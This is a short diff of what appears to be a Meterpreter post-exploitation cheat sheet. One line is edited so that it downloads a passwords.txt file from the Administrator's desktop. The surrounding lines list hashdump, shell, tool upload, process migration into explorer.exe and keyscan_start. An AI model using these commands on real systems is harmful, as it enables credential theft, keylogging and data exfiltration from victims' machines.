@@ -139,7 +139,7 @@ hashdump
 screenshot
 shell
 upload /path/to/tool.exe C:\\Windows\\Temp\\
-download C:\\Users\\<USER>\\Desktop\\passwords.txt
+download C:\\Users\\Administrator\\Desktop\\passwords.txt
 ps
 migrate -N explorer.exe
 keyscan_start
